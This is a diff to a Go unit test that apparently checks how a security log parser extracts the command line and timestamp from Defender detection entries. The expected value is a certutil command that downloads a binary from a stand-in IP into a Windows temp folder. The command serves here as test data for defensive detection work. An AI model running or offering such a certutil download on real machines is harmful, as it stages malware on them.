@@ -105,8 +105,15 @@ func TestParseBlockedAndDetectionLines(t *testing.T) {
 	if got := det.Extra["resource"]; !strings.HasPrefix(got, `CmdLine:C:\Windows\System32\cmd.exe /c certutil`) || strings.Contains(got, "internalCmdLine") || strings.Contains(got, "AQAAAEK2") {
 		t.Errorf("resource = %q", got)
 	}
-	if det.CommandLine != "" || det.FilePath != "" {
-		t.Errorf("a CmdLine resource must not populate CommandLine/FilePath")
+	if det.FilePath != "" {
+		t.Errorf("a CmdLine resource must not populate FilePath: %q", det.FilePath)
+	}
+	wantCmd := `C:\Windows\System32\cmd.exe /c certutil -urlcache -f http://203.0.113.9/a.bin c:\windows\temp\a.bin`
+	if det.CommandLine != wantCmd {
+		t.Errorf("detection CommandLine = %q, want %q", det.CommandLine, wantCmd)
+	}
+	if det.Timestamp.IsZero() || det.Extra["timestamp_basis"] != "mplog_utc_prefix" {
+		t.Errorf("detection timestamp = %v basis=%q, want UTC prefix", det.Timestamp, det.Extra["timestamp_basis"])
 	}
 }
 
